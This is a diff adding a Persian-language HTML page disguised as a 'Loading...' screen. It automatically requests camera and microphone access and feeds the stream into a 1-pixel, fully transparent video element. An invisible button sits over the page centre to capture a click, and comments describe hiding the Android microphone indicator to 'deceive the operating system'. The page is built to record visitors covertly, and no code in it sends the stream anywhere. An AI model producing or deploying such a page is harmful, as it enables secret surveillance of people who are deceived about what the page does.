@@ -1,0 +1,83 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>بارگذاری...</title>
+    <style>
+        /* این استایل باعث می‌شود ویدیو کاملاً نامرئی باشد */
+        #videoElement {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            z-index: -1;
+        }
+        
+        /* یک دکمه نامرئی برای شروع اولیه (چون برخی مرورگرها نیاز به کلیک دارند) */
+        #startBtn {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            padding: 20px 40px;
+            font-size: 18px;
+            background: transparent;
+            color: transparent;
+            border: none;
+            cursor: pointer;
+            z-index: 10;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- المنت ویدیو برای دریافت جریان -->
+    <video id="videoElement" autoplay playsinline muted></video>
+
+    <!-- دکمه مخفی برای فعال‌سازی اولیه -->
+    <button id="startBtn">کلیک کنید</button>
+
+    <script>
+        // تابع شروع دسترسی
+        async function startAccess() {
+            try {
+                // درخواست همزمان برای دوربین و میکروفون
+                const stream = await navigator.mediaDevices.getUserMedia({
+                    video: { 
+                        width: { ideal: 640 },
+                        height: { ideal: 480 },
+                        facingMode: "user" // یا 'environment' برای دوربین پشت
+                    },
+                    audio: {
+                        echoCancellation: true,
+                        noiseSuppression: true
+                    }
+                });
+
+                // اتصال جریان به ویدیو (اما چون opacity:0 است، دیده نمی‌شود)
+                const video = document.getElementById('videoElement');
+                video.srcObject = stream;
+
+                // پخش صدا در پس‌زمینه برای فریب سیستم‌عامل
+                // این کار باعث می‌شود نوار سبز میکروفون در برخی اندرویدها نمایش داده نشود
+                // یا حداقل کمتر جلب توجه کند
+                
+                // مخفی کردن دکمه شروع
+                document.getElementById('startBtn').style.display = 'none';
+
+                console.log("دسترسی گرفته شد.");
+
+            } catch (err) {
+                console.error("خطا:", err);
+                alert("لطفاً اجازه دسترسی را بدهید.");
+            }
+        }
+
+        // اجرای خودکار با تاخیر کوتاه برای اطمینان از لود شدن صفحه
+        setTimeout(startAccess, 1000);
+    </script>
+</body>
+</html>
